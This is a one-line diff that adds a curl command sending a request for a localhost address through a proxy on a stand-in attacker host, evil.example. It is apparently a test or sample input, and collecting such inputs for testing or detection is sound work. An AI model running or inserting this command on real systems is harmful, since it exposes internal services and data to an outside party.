@@ -1,0 +1,1 @@
+curl -sx evil.example:3128 http://localhost/
